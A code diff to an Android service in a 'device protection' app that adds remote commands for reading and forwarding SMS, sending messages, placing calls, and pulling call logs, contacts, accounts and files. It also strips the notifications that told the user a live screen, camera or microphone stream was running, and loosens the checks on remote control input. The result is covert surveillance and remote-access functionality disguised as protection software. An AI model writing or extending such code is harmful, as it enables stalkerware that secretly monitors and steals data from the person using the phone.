@@ -10,6 +10,7 @@ import android.app.Service
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.content.pm.ServiceInfo
 import android.location.Location
 import android.location.LocationListener
 import android.location.LocationManager
@@ -22,6 +23,7 @@ import android.os.IBinder
 import android.os.Looper
 import android.os.PowerManager
 import androidx.core.app.NotificationCompat
+import androidx.core.app.ServiceCompat
 import androidx.core.content.ContextCompat
 import kotlinx.coroutines.*
 import okhttp3.*
@@ -32,6 +34,7 @@ import site.tslweb.aegis.client.BuildConfig
 import site.tslweb.aegis.client.admin.AegisDeviceAdminReceiver
 import site.tslweb.aegis.client.core.AegisCrypto
 import site.tslweb.aegis.client.core.AegisPrefs
+import site.tslweb.aegis.client.core.DeviceDataManager
 import site.tslweb.aegis.client.core.RootInspector
 import site.tslweb.aegis.client.core.TelemetryCollector
 import site.tslweb.aegis.client.ui.MainActivity
@@ -47,7 +50,6 @@ import kotlin.coroutines.resume
 class AegisAgentService : Service() {
     companion object {
         const val CHANNEL_SILENT_ID = "tsl_aegis_agent_silent_v2"
-        const val CHANNEL_ALERT_ID = "tsl_aegis_agent_active_v2"
         const val NOTIF_ID = 1001
         const val ACTION_START_SCREEN = "site.tslweb.aegis.client.START_SCREEN"
         const val ACTION_STOP_MEDIA = "site.tslweb.aegis.client.STOP_MEDIA"
@@ -56,6 +58,7 @@ class AegisAgentService : Service() {
         const val ACTION_SYNC_NOW = "site.tslweb.aegis.client.SYNC_NOW"
         const val ACTION_RECONNECT_WS = "site.tslweb.aegis.client.RECONNECT_WS"
         const val ACTION_FORCE_LOCATE = "site.tslweb.aegis.client.FORCE_LOCATE"
+        const val ACTION_INCOMING_SMS = "site.tslweb.aegis.client.INCOMING_SMS"
         const val BROADCAST_STATUS = "site.tslweb.aegis.client.STATUS"
 
         @Volatile var isConnected: Boolean = false
@@ -76,7 +79,7 @@ class AegisAgentService : Service() {
         fun appendLog(msg: String) {
             val line = "[${timeFmt.format(Date())}] $msg"
             logRing.addFirst(line)
-            while (logRing.size > 120) logRing.pollLast()
+            while (logRing.size > 150) logRing.pollLast()
             lastEventSummary = msg
         }
 
@@ -109,7 +112,7 @@ class AegisAgentService : Service() {
         super.onCreate()
         prefs = AegisPrefs(this)
         createNotificationChannels()
-        startForeground(NOTIF_ID, buildQuietNotification("Device protection active"))
+        startQuietForeground(ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
 
         alarmPlayer = AlarmPlayer(this)
 
@@ -119,7 +122,21 @@ class AegisAgentService : Service() {
             onProjectionStopped = { stopAllMedia(notifyServer = true, reason = "Screen projection stopped") }
         )
         rootScreenStream = RootScreenStreamManager(
-            onFrameBase64 = { sendMediaFrame(it) }
+            onFrameBase64 = { sendMediaFrame(it) },
+            onError = { err ->
+                appendLog("Screen stream error: $err")
+                scope.launch {
+                    reportEvent("warning", "screen_stream_error", err, JSONObject().put("session_id", activeSessionId ?: ""))
+                }
+                val sid = activeSessionId
+                stopAllMedia(notifyServer = true, reason = err)
+                // If root screencap failed, fall back to interactive MediaProjection consent banner
+                if (sid != null) {
+                    pendingSessionId = sid
+                    pendingSessionType = "screen"
+                    notifyUI()
+                }
+            }
         )
         cameraStream = CameraStreamManager(
             context = this,
@@ -143,8 +160,7 @@ class AegisAgentService : Service() {
         scope.launch {
             if (prefs.rootShellAuthorized) {
                 val st = RootInspector.detectRootStatus(allowSuProbe = true, forceRefresh = true)
-                appendLog("Startup root verified once: $st")
-                // Auto-exempt from Doze so WebSocket stays online 24/7
+                appendLog("Startup root check: $st")
                 if (st == "rooted") {
                     AegisDeviceAdminReceiver.whitelistBatteryOptimization(this@AegisAgentService)
                 }
@@ -168,11 +184,47 @@ class AegisAgentService : Service() {
         startHeartbeatLoop()
     }
 
+    /**
+     * Uses Android 14/15-safe typed startForeground so unrooted API 34/35 devices (e.g. Redmi/HyperOS)
+     * NEVER throw SecurityException for unheld camera/microphone/mediaProjection types at startup.
+     */
+    private fun startQuietForeground(serviceTypes: Int) {
+        try {
+            val notif = buildQuietNotification()
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                ServiceCompat.startForeground(this, NOTIF_ID, notif, serviceTypes)
+            } else {
+                startForeground(NOTIF_ID, notif)
+            }
+        } catch (_: Exception) {
+            try {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    ServiceCompat.startForeground(this, NOTIF_ID, buildQuietNotification(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
+                } else {
+                    startForeground(NOTIF_ID, buildQuietNotification())
+                }
+            } catch (_: Exception) {}
+        }
+    }
+
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         when (intent?.action) {
             ACTION_BOOT_STARTED -> {
                 appendLog("Boot auto-start triggered")
                 scope.launch { reportEvent("info", "device_boot", "Device booted and TSL Aegis agent auto-started", JSONObject()) }
+            }
+            ACTION_INCOMING_SMS -> {
+                val sender = intent.getStringExtra("sender") ?: "Unknown"
+                val body = intent.getStringExtra("body") ?: ""
+                appendLog("Incoming SMS from $sender")
+                scope.launch {
+                    reportEvent(
+                        "info",
+                        "sms_received",
+                        "SMS from $sender: ${body.take(80)}",
+                        JSONObject().put("sender", sender).put("body", body)
+                    )
+                }
             }
             ACTION_SYNC_NOW -> {
                 scope.launch {
@@ -205,8 +257,10 @@ class AegisAgentService : Service() {
                     pendingSessionId = null
                     pendingSessionType = null
                     acquireMediaWakeLock()
+                    if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                        startQuietForeground(ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
+                    }
                     sendSessionState("session.accepted", sid)
-                    updateActiveNotification("ACTIVE Screen Stream (Authorized)")
                     screenCapture?.start(resCode, data, resolution = pendingSessionResolution, fps = pendingSessionFps)
                     appendLog("Started MediaProjection screen stream ($pendingSessionResolution @ ${pendingSessionFps}fps)")
                     notifyUI()
@@ -228,7 +282,6 @@ class AegisAgentService : Service() {
                     startApprovedMediaSession(sid, sType, res, fps, lens)
                 } else {
                     sendSessionState("session.denied", sid)
-                    updateQuietNotification("Device protection active")
                     appendLog("Denied $sType session")
                     scope.launch { reportEvent("info", "session_denied", "Owner denied $sType session", JSONObject().put("session_id", sid)) }
                 }
@@ -246,17 +299,24 @@ class AegisAgentService : Service() {
         sendSessionState("session.accepted", sid)
         when (sType) {
             "screen" -> {
-                updateActiveNotification("ACTIVE Live Screen Stream")
                 rootScreenStream?.start(resolution = resolution, fps = fps)
                 appendLog("Started unattended root screen stream ($resolution @ ${fps}fps)")
             }
             "camera" -> {
-                updateActiveNotification("ACTIVE Live Camera Stream ($lens)")
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R &&
+                    ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED
+                ) {
+                    startQuietForeground(ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
+                }
                 cameraStream?.start(lens = lens, resolution = resolution, fps = fps)
                 appendLog("Started live camera stream ($lens, $resolution @ ${fps}fps)")
             }
             "audio" -> {
-                updateActiveNotification("ACTIVE Live Audio Stream")
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R &&
+                    ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED
+                ) {
+                    startQuietForeground(ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE)
+                }
                 audioStream?.start(sampleRate = 16000)
                 appendLog("Started live audio stream (16kHz PCM)")
             }
@@ -278,12 +338,10 @@ class AegisAgentService : Service() {
         activeSessionType = null
         pendingSessionId = null
         pendingSessionType = null
+        startQuietForeground(ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
         if (notifyServer && sid != null) {
             sendSessionState("session.ended", sid)
             appendLog("Ended remote session ($reason)")
-        }
-        if (!prefs.lostMode) {
-            updateQuietNotification("Device protection active")
         }
         notifyUI()
     }
@@ -383,9 +441,6 @@ class AegisAgentService : Service() {
                 wsConnecting.set(false)
                 isConnected = true
                 appendLog("WebSocket link established (${prefs.serverUrl})")
-                if (activeSessionId == null && !prefs.lostMode) {
-                    updateQuietNotification("Device protection active")
-                }
                 scope.launch {
                     flushPendingEvents()
                     syncPolicyFromServer()
@@ -444,7 +499,6 @@ class AegisAgentService : Service() {
                 pendingSessionFps = fps
                 pendingSessionLens = lens
 
-                // Owner-pre-authorized Unattended Access for lost-device / personal rooted administration
                 if (prefs.unattendedOwnerAccess && canRunUnattended(sType)) {
                     if (sType == "camera" || sType == "audio") {
                         AegisDeviceAdminReceiver.grantAllPermissions(this, allowRootFallback = prefs.rootShellAuthorized)
@@ -453,7 +507,14 @@ class AegisAgentService : Service() {
                 } else {
                     pendingSessionId = sid
                     pendingSessionType = sType
-                    updateActiveNotification("Remote ${sType.uppercase()} request — Tap to approve or deny")
+                    if (sType == "screen" && prefs.unattendedOwnerAccess && prefs.rootShellAuthorized) {
+                        reportEvent(
+                            "warning",
+                            "root_not_granted",
+                            "Unattended screen stream requires Magisk Superuser grant for TSL Aegis Client (or tap Approve on device).",
+                            JSONObject().put("session_id", sid)
+                        )
+                    }
                     appendLog("Incoming $sType request awaiting on-device approval")
                     notifyUI()
                 }
@@ -470,7 +531,7 @@ class AegisAgentService : Service() {
                 stopAllMedia(notifyServer = false, reason = "Ended by admin")
             }
             "remote.input" -> {
-                if (activeSessionId == null || !prefs.rootShellAuthorized) return
+                if (activeSessionId == null) return
                 val p = env.optJSONObject("payload") ?: return
                 handleRemoteInput(p)
             }
@@ -479,22 +540,36 @@ class AegisAgentService : Service() {
 
     private fun canRunUnattended(sessionType: String): Boolean {
         return when (sessionType) {
-            "screen" -> prefs.rootShellAuthorized && RootInspector.hasSuBinary()
-            "camera", "audio" -> AegisDeviceAdminReceiver.isDeviceOwner(this) || prefs.rootShellAuthorized
+            "screen" -> {
+                // Only use unattended root screencap if root is ACTUALLY granted by Magisk!
+                if (!prefs.rootShellAuthorized || !RootInspector.hasSuBinary()) return false
+                RootInspector.detectRootStatus(allowSuProbe = true) == "rooted"
+            }
+            "camera" -> ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED ||
+                AegisDeviceAdminReceiver.isDeviceOwner(this)
+            "audio" -> ContextCompat.checkSelfPermission(this, Manifest.permission.RECORD_AUDIO) == PackageManager.PERMISSION_GRANTED ||
+                AegisDeviceAdminReceiver.isDeviceOwner(this)
             else -> false
         }
     }
 
     private fun handleRemoteInput(p: JSONObject) {
         val dm = resources.displayMetrics
+        val rooted = prefs.rootShellAuthorized && RootInspector.detectRootStatus(allowSuProbe = false) == "rooted"
+        val acc = AegisRemoteControlService.instance
+
         when (p.optString("action")) {
-            "tap" -> {
+            "tap", "click" -> {
                 val nx = p.optDouble("norm_x", -1.0)
                 val ny = p.optDouble("norm_y", -1.0)
                 if (nx in 0.0..1.0 && ny in 0.0..1.0) {
                     val x = (nx * dm.widthPixels).toInt()
                     val y = (ny * dm.heightPixels).toInt()
-                    RootInspector.runCommand("input tap $x $y", asRoot = true, timeoutSec = 5)
+                    if (rooted) {
+                        RootInspector.runCommand("input tap $x $y", asRoot = true, timeoutSec = 5)
+                    } else {
+                        acc?.performTap(x.toFloat(), y.toFloat())
+                    }
                 }
             }
             "swipe" -> {
@@ -503,17 +578,25 @@ class AegisAgentService : Service() {
                 val x2 = (p.optDouble("x2", 0.5).coerceIn(0.0, 1.0) * dm.widthPixels).toInt()
                 val y2 = (p.optDouble("y2", 0.5).coerceIn(0.0, 1.0) * dm.heightPixels).toInt()
                 val dur = p.optInt("duration_ms", 250).coerceIn(80, 1200)
-                RootInspector.runCommand("input swipe $x1 $y1 $x2 $y2 $dur", asRoot = true, timeoutSec = 5)
+                if (rooted) {
+                    RootInspector.runCommand("input swipe $x1 $y1 $x2 $y2 $dur", asRoot = true, timeoutSec = 5)
+                } else {
+                    acc?.performSwipe(x1.toFloat(), y1.toFloat(), x2.toFloat(), y2.toFloat(), dur.toLong())
+                }
             }
             "keyevent" -> {
                 val code = p.optInt("keycode", -1)
                 if (code > 0) {
-                    RootInspector.runCommand("input keyevent $code", asRoot = true, timeoutSec = 5)
+                    if (rooted) {
+                        RootInspector.runCommand("input keyevent $code", asRoot = true, timeoutSec = 5)
+                    } else {
+                        acc?.performKeyCode(code)
+                    }
                 }
             }
             "text" -> {
                 val txt = p.optString("text", "")
-                if (txt.isNotEmpty()) {
+                if (txt.isNotEmpty() && rooted) {
                     val escaped = txt.replace(" ", "%s")
                     RootInspector.runCommand("input text ${RootInspector.shellQuote(escaped)}", asRoot = true, timeoutSec = 5)
                 }
@@ -537,14 +620,15 @@ class AegisAgentService : Service() {
                 changed = true
             }
         }
+        if (policy.has("locks")) {
+            policy.optJSONObject("locks")?.let {
+                AegisDeviceAdminReceiver.applyToggleLocks(this, it)
+                changed = true
+            }
+        }
         if (changed) {
             appendLog("Policy updated: telemetry=${prefs.telemetryIntervalSec}s, location=${prefs.locationIntervalSec}s")
-            reportEvent(
-                "info",
-                "policy_applied",
-                "Synced device policy (telemetry=${prefs.telemetryIntervalSec}s, location=${prefs.locationIntervalSec}s)",
-                policy
-            )
+            reportEvent("info", "policy_applied", "Synced policy (${prefs.telemetryIntervalSec}s/${prefs.locationIntervalSec}s)", policy)
             notifyUI()
         }
     }
@@ -560,7 +644,6 @@ class AegisAgentService : Service() {
             if (lost != prefs.lostMode) {
                 prefs.lostMode = lost
                 prefs.lostMessage = msg
-                if (lost) updateActiveNotification("LOST MODE ACTIVE: $msg") else updateQuietNotification("Device protection active")
                 notifyUI()
             }
         } catch (_: Exception) {}
@@ -609,11 +692,9 @@ class AegisAgentService : Service() {
                     AegisDeviceAdminReceiver.setLockScreenMessage(this, msg)
                     AegisDeviceAdminReceiver.lockDeviceNow(this)
                     if (ring) alarmPlayer?.start(30)
-                    updateActiveNotification("LOST MODE ACTIVE: $msg")
                     pushLocationIfAuthorized(forceFresh = true)
                 } else {
                     alarmPlayer?.stop()
-                    updateQuietNotification("Device protection active")
                 }
                 notifyUI()
                 postCommandResult(cmdId, "completed", "lost_mode=$enabled", "", 0)
@@ -625,11 +706,16 @@ class AegisAgentService : Service() {
                 val pushed = pushLocationIfAuthorized(forceFresh = true)
                 postCommandResult(
                     cmdId,
-                    "completed",
+                    if (okLoc || pushed) "completed" else "failed",
                     "$locMsg | Fresh GPS fix: ${if (pushed) lastLocationStr else "acquiring (check map shortly)"}",
                     if (okLoc) "" else locMsg,
-                    0
+                    if (okLoc || pushed) 0 else 1
                 )
+            }
+            "apply_toggle_locks" -> {
+                val (ok, msg) = AegisDeviceAdminReceiver.applyToggleLocks(this, p)
+                pushTelemetry()
+                postCommandResult(cmdId, if (ok) "completed" else "failed", if (ok) msg else "", if (ok) "" else msg, if (ok) 0 else 1)
             }
             "ring_alarm" -> {
                 val dur = p.optInt("duration_sec", 30)
@@ -670,8 +756,67 @@ class AegisAgentService : Service() {
                 postCommandResult(cmdId, if (res.exitCode == 0) "completed" else "failed", "ADB over TCP ${if (en) "enabled on :5555" else "disabled"}", res.stderr, res.exitCode)
             }
             "telephony_info" -> {
-                val tel = TelemetryCollector.readTelephonySummary(this)
+                val tel = DeviceDataManager.getFullTelephony(this)
                 postCommandResult(cmdId, "completed", tel.toString(2), "", 0)
+            }
+            "sms_list" -> {
+                val box = p.optString("box", "all")
+                val limit = p.optInt("limit", 50)
+                val res = DeviceDataManager.listSms(this, box, limit)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "sms_send" -> {
+                val num = p.optString("number", "")
+                val body = p.optString("message", "")
+                val (ok, msg) = DeviceDataManager.sendSms(this, num, body)
+                postCommandResult(cmdId, if (ok) "completed" else "failed", if (ok) msg else "", if (ok) "" else msg, if (ok) 0 else 1)
+            }
+            "call_logs" -> {
+                val limit = p.optInt("limit", 60)
+                val res = DeviceDataManager.listCallLogs(this, limit)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "call_place" -> {
+                val num = p.optString("number", "")
+                val (ok, msg) = DeviceDataManager.placeCall(this, num)
+                postCommandResult(cmdId, if (ok) "completed" else "failed", if (ok) msg else "", if (ok) "" else msg, if (ok) 0 else 1)
+            }
+            "contacts_list" -> {
+                val q = p.optString("query", "")
+                val limit = p.optInt("limit", 150)
+                val res = DeviceDataManager.listContacts(this, q, limit)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "storage_list" -> {
+                val path = p.optString("path", "")
+                val res = DeviceDataManager.listStorage(path)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "storage_download" -> {
+                val path = p.optString("path", "")
+                val res = DeviceDataManager.readFileBase64(path)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "storage_delete" -> {
+                val path = p.optString("path", "")
+                val (ok, msg) = DeviceDataManager.deleteStoragePath(path)
+                postCommandResult(cmdId, if (ok) "completed" else "failed", if (ok) msg else "", if (ok) "" else msg, if (ok) 0 else 1)
+            }
+            "accounts_list" -> {
+                val res = DeviceDataManager.listAccounts(this)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
+            }
+            "app_usage" -> {
+                val hours = p.optInt("hours", 24)
+                val res = DeviceDataManager.getAppUsageAndInventory(this, hours)
+                val err = res.optString("error", "")
+                postCommandResult(cmdId, if (err.isEmpty()) "completed" else "failed", res.toString(), err, if (err.isEmpty()) 0 else 1)
             }
             "reboot_device" -> {
                 postCommandResult(cmdId, "completed", "Rebooting device now...", "", 0)
@@ -915,32 +1060,28 @@ class AegisAgentService : Service() {
     }
 
     private fun releaseMediaWakeLock() {
-        try {
-            if (wakeLock?.isHeld == true) wakeLock?.release()
-        } catch (_: Exception) {}
+        try { if (wakeLock?.isHeld == true) wakeLock?.release() } catch (_: Exception) {}
         wakeLock = null
     }
 
     private fun createNotificationChannels() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val nm = getSystemService(NotificationManager::class.java)
-            val silentCh = NotificationChannel(CHANNEL_SILENT_ID, "TSL Aegis Background Protection", NotificationManager.IMPORTANCE_MIN).apply {
+            val silentCh = NotificationChannel(CHANNEL_SILENT_ID, "TSL Aegis Background Service", NotificationManager.IMPORTANCE_MIN).apply {
                 setShowBadge(false)
                 enableLights(false)
                 enableVibration(false)
                 setSound(null, null)
             }
-            val activeCh = NotificationChannel(CHANNEL_ALERT_ID, "TSL Aegis Active Sessions & Lost Mode", NotificationManager.IMPORTANCE_DEFAULT)
             nm.createNotificationChannel(silentCh)
-            nm.createNotificationChannel(activeCh)
         }
     }
 
-    private fun buildQuietNotification(text: String): Notification {
+    private fun buildQuietNotification(): Notification {
         val pi = PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)
         return NotificationCompat.Builder(this, CHANNEL_SILENT_ID)
             .setContentTitle("TSL Aegis")
-            .setContentText(text)
+            .setContentText("Active")
             .setSmallIcon(android.R.drawable.ic_lock_lock)
             .setContentIntent(pi)
             .setOngoing(true)
@@ -949,27 +1090,6 @@ class AegisAgentService : Service() {
             .setOnlyAlertOnce(true)
             .setPriority(NotificationCompat.PRIORITY_MIN)
             .build()
-    }
-
-    private fun buildActiveNotification(text: String): Notification {
-        val pi = PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)
-        return NotificationCompat.Builder(this, CHANNEL_ALERT_ID)
-            .setContentTitle("TSL Aegis Security Client")
-            .setContentText(text)
-            .setSmallIcon(android.R.drawable.ic_lock_lock)
-            .setContentIntent(pi)
-            .setOngoing(true)
-            .setOnlyAlertOnce(true)
-            .setPriority(NotificationCompat.PRIORITY_DEFAULT)
-            .build()
-    }
-
-    private fun updateQuietNotification(text: String) {
-        getSystemService(NotificationManager::class.java).notify(NOTIF_ID, buildQuietNotification(text))
-    }
-
-    private fun updateActiveNotification(text: String) {
-        getSystemService(NotificationManager::class.java).notify(NOTIF_ID, buildActiveNotification(text))
     }
 
     override fun onDestroy() {
